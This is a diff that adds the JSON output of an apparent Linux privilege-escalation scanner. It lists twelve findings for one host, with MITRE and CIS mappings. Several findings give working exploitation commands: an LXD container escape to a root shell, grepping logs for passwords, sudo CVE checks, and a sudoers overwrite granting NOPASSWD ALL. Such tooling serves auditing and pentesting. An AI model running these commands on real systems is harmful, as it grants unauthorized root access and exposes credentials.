@@ -1,0 +1,252 @@
+{
+  "os": "linux",
+  "total": 12,
+  "findings": [
+    {
+      "type": "lxd_group",
+      "severity": "CRITICAL",
+      "group_name": "lxd",
+      "description": "current user is in lxd group — LXD container escape to root",
+      "commands": [
+        "# If lxd is not initialized yet: lxd init --auto",
+        "lxc image import /path/to/alpine.tar.gz --alias pwn 2>/dev/null || lxc image list  # use existing image",
+        "lxc init pwn privesc -c security.privileged=true 2>/dev/null",
+        "lxc config device add privesc host-root disk source=/ path=/r recursive=true",
+        "lxc start privesc",
+        "lxc exec privesc -- /bin/sh",
+        "# Inside container: chroot /r /bin/bash  -> root shell on host filesystem",
+        "# Offline image builder: github.com/saghul/lxd-alpine-builder"
+      ],
+      "primary_command": [
+        "lxc image import /path/to/alpine.tar.gz --alias pwn 2>/dev/null || lxc image list  # use existing image",
+        "lxc init pwn privesc -c security.privileged=true 2>/dev/null",
+        "lxc config device add privesc host-root disk source=/ path=/r recursive=true",
+        "lxc start privesc",
+        "lxc exec privesc -- /bin/sh"
+      ],
+      "other_commands": [
+        "# If lxd is not initialized yet: lxd init --auto",
+        "# Inside container: chroot /r /bin/bash  -> root shell on host filesystem",
+        "# Offline image builder: github.com/saghul/lxd-alpine-builder"
+      ],
+      "certainty": "certain",
+      "mitre_attack": "T1611 - Escape to Host",
+      "cis_control": "CIS Control 4.8 - Uninstall or Disable Unnecessary Services"
+    },
+    {
+      "type": "capabilities",
+      "severity": "HIGH",
+      "binary": "ping",
+      "full_path": "/usr/bin/ping",
+      "caps": "cap_net_raw+ep",
+      "commands": [],
+      "primary_command": [],
+      "other_commands": [],
+      "certainty": "conditional",
+      "effect": "open raw sockets (packet sniffing; low direct privesc value)",
+      "mitre_attack": "T1548 - Abuse Elevation Control Mechanism",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    },
+    {
+      "type": "group",
+      "severity": "HIGH",
+      "group": "adm",
+      "description": "adm group can read system logs - may contain passwords",
+      "commands": [
+        "grep -r 'password\\|passwd\\|secret' /var/log/ 2>/dev/null",
+        "cat /var/log/auth.log | grep -i 'password'"
+      ],
+      "primary_command": [],
+      "other_commands": [
+        "grep -r 'password\\|passwd\\|secret' /var/log/ 2>/dev/null",
+        "cat /var/log/auth.log | grep -i 'password'"
+      ],
+      "certainty": "conditional",
+      "mitre_attack": "T1078 - Valid Accounts",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    },
+    {
+      "type": "sudo_cve",
+      "severity": "CRITICAL",
+      "cve": "CVE-2021-3156",
+      "name": "Baron Samedit",
+      "commands": [
+        "# CVE-2021-3156 Baron Samedit — installed sudo 1.8.21p2 is in the vulnerable range",
+        "sudoedit -s Y",
+        "# password prompt = vulnerable; help text = patched",
+        "# PoC: git clone https://github.com/blasty/CVE-2021-3156 && cd CVE-2021-3156 && make && ./exploit",
+        "# Version-only match: distro backports can patch without changing the version — verify with `sudo --version` and your package changelog (dpkg -l sudo / rpm -q sudo)"
+      ],
+      "primary_command": [
+        "sudoedit -s Y"
+      ],
+      "other_commands": [
+        "# CVE-2021-3156 Baron Samedit — installed sudo 1.8.21p2 is in the vulnerable range",
+        "# password prompt = vulnerable; help text = patched",
+        "# PoC: git clone https://github.com/blasty/CVE-2021-3156 && cd CVE-2021-3156 && make && ./exploit",
+        "# Version-only match: distro backports can patch without changing the version — verify with `sudo --version` and your package changelog (dpkg -l sudo / rpm -q sudo)"
+      ],
+      "certainty": "needs-check",
+      "verify": "sudoedit -s Y",
+      "mitre_attack": "T1548.003 - Sudo and Sudo Caching",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    },
+    {
+      "type": "sudo_cve",
+      "severity": "CRITICAL",
+      "cve": "CVE-2019-14287",
+      "name": "sudo -u#-1 bypass",
+      "commands": [
+        "# CVE-2019-14287 sudo -u#-1 bypass — installed sudo 1.8.21p2 is in the vulnerable range",
+        "sudo --version",
+        "# needs a sudoers rule like: (ALL, !root) NOPASSWD: <cmd>",
+        "sudo -u#-1 id",
+        "# Version-only match: distro backports can patch without changing the version — verify with `sudo --version` and your package changelog (dpkg -l sudo / rpm -q sudo)"
+      ],
+      "primary_command": [
+        "sudo --version",
+        "sudo -u#-1 id"
+      ],
+      "other_commands": [
+        "# CVE-2019-14287 sudo -u#-1 bypass — installed sudo 1.8.21p2 is in the vulnerable range",
+        "# needs a sudoers rule like: (ALL, !root) NOPASSWD: <cmd>",
+        "# Version-only match: distro backports can patch without changing the version — verify with `sudo --version` and your package changelog (dpkg -l sudo / rpm -q sudo)"
+      ],
+      "certainty": "needs-check",
+      "verify": "sudo --version",
+      "mitre_attack": "T1548.003 - Sudo and Sudo Caching",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    },
+    {
+      "type": "sudo_cve",
+      "severity": "CRITICAL",
+      "cve": "CVE-2023-22809",
+      "name": "sudoedit EDITOR args injection",
+      "commands": [
+        "# CVE-2023-22809 sudoedit EDITOR args injection — installed sudo 1.8.21p2 is in the vulnerable range",
+        "sudo --version",
+        "# needs a sudoedit rule for a file you can edit, e.g.: sudoedit /etc/hosts",
+        "EDITOR='vim -- /etc/sudoers' sudoedit /etc/hosts",
+        "# in vim: :wq overwrites /etc/sudoers — add: ALL ALL=(ALL) NOPASSWD: ALL",
+        "# Version-only match: distro backports can patch without changing the version — verify with `sudo --version` and your package changelog (dpkg -l sudo / rpm -q sudo)"
+      ],
+      "primary_command": [
+        "sudo --version",
+        "EDITOR='vim -- /etc/sudoers' sudoedit /etc/hosts"
+      ],
+      "other_commands": [
+        "# CVE-2023-22809 sudoedit EDITOR args injection — installed sudo 1.8.21p2 is in the vulnerable range",
+        "# needs a sudoedit rule for a file you can edit, e.g.: sudoedit /etc/hosts",
+        "# in vim: :wq overwrites /etc/sudoers — add: ALL ALL=(ALL) NOPASSWD: ALL",
+        "# Version-only match: distro backports can patch without changing the version — verify with `sudo --version` and your package changelog (dpkg -l sudo / rpm -q sudo)"
+      ],
+      "certainty": "needs-check",
+      "verify": "sudo --version",
+      "mitre_attack": "T1548.003 - Sudo and Sudo Caching",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    },
+    {
+      "type": "suid",
+      "severity": "INFO",
+      "binary": "su",
+      "full_path": "/bin/su",
+      "commands": [],
+      "primary_command": [],
+      "other_commands": [],
+      "certainty": "needs-check",
+      "mitre_attack": "T1548.001 - Setuid and Setgid",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    },
+    {
+      "type": "suid",
+      "severity": "INFO",
+      "binary": "mount",
+      "full_path": "/bin/mount",
+      "commands": [],
+      "primary_command": [],
+      "other_commands": [],
+      "certainty": "needs-check",
+      "mitre_attack": "T1548.001 - Setuid and Setgid",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    },
+    {
+      "type": "suid",
+      "severity": "INFO",
+      "binary": "umount",
+      "full_path": "/bin/umount",
+      "commands": [],
+      "primary_command": [],
+      "other_commands": [],
+      "certainty": "needs-check",
+      "mitre_attack": "T1548.001 - Setuid and Setgid",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    },
+    {
+      "type": "suid",
+      "severity": "INFO",
+      "binary": "passwd",
+      "full_path": "/usr/bin/passwd",
+      "commands": [],
+      "primary_command": [],
+      "other_commands": [],
+      "certainty": "needs-check",
+      "mitre_attack": "T1548.001 - Setuid and Setgid",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    },
+    {
+      "type": "suid",
+      "severity": "INFO",
+      "binary": "newgrp",
+      "full_path": "/usr/bin/newgrp",
+      "commands": [],
+      "primary_command": [],
+      "other_commands": [],
+      "certainty": "needs-check",
+      "mitre_attack": "T1548.001 - Setuid and Setgid",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    },
+    {
+      "type": "suid",
+      "severity": "INFO",
+      "binary": "gpasswd",
+      "full_path": "/usr/bin/gpasswd",
+      "commands": [],
+      "primary_command": [],
+      "other_commands": [],
+      "certainty": "needs-check",
+      "mitre_attack": "T1548.001 - Setuid and Setgid",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    }
+  ],
+  "schema_version": 2,
+  "tool_version": "1.0.0",
+  "coverage": {
+    "sections_parsed": 6,
+    "modules_total": 30,
+    "modules_matched": 15,
+    "modules_without_section": [
+      "doas",
+      "writable_passwd",
+      "shadow_readable",
+      "path_hijack",
+      "nfs",
+      "systemd_service",
+      "logrotate",
+      "mysql_udf",
+      "docker_sock",
+      "credentials",
+      "motd_writable",
+      "tmux_socket",
+      "service_binary",
+      "ssh_keys",
+      "writable_exec_script"
+    ],
+    "truncated_suspicion": false
+  },
+  "gtfobins": {
+    "source": "",
+    "snapshot_date": "",
+    "entries": 426,
+    "notes": ""
+  }
+}
